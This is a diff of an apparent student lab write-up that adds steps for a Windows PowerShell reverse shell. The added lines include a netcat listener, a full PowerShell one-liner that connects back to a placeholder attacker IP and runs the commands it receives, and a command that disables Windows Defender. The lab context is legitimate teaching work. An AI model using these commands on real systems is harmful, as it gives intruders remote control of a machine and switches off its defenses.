@@ -19,12 +19,22 @@ Using the reverse shell (starting a NetCat session and using the simple PHP back
 ![image](https://user-images.githubusercontent.com/71037439/227796845-a8c1444c-1f95-4be4-8959-42da4650abbd.png)
  
 Above you can see that it was possible to run commands against the machine such as `whoami`.
-## Windows PowerShell Reverse Shell
+## Windows PowerShell Reverse Shell 
+Start by running a NetCat session on the attacking box, ex.:
+```kali
+nc -nlvp [PORT_NUM]
+``` 
+Now we need to send a request from the target to the attacker. 
 
-Disable Antivirus (until next reboot) via PowerShell:
+PowerShell run from cmd.exe on a Windows machine:
+```PowerShell
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('[ATTACKER_IP]',[ATTACKER_PORT]); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+``` 
+Make sure to replace [ATTACKER_IP] and [ATTACKER_PORT] with their respective values (in this case it was the IP of the Kali box and the port specified in the NetCat command). In order for this to work, Windows Defender Antivirus must be disabled: Disable Antivirus (until next reboot) via PowerShell:
 ```PowerShell
 Set-MpPreference -DisableRealtimeMonitoring $true
-```
+```  
+If this runs without errors you should be able to enter Windows commands from the Kali box.
 # Issues and Troubleshooting
 One of the major issues I faced while working on this lab was the setup/implementation of the script on Pippin. It took lots of trial and error, and eventually a short conversation with the professor to clarify a stable process. I'd found an appropriate way of executing the reverse shell, however, I needed to ensure that the URL was reading properly. I achieved this with the URL encoding that was recommended to me.
 # Questions/Reflection
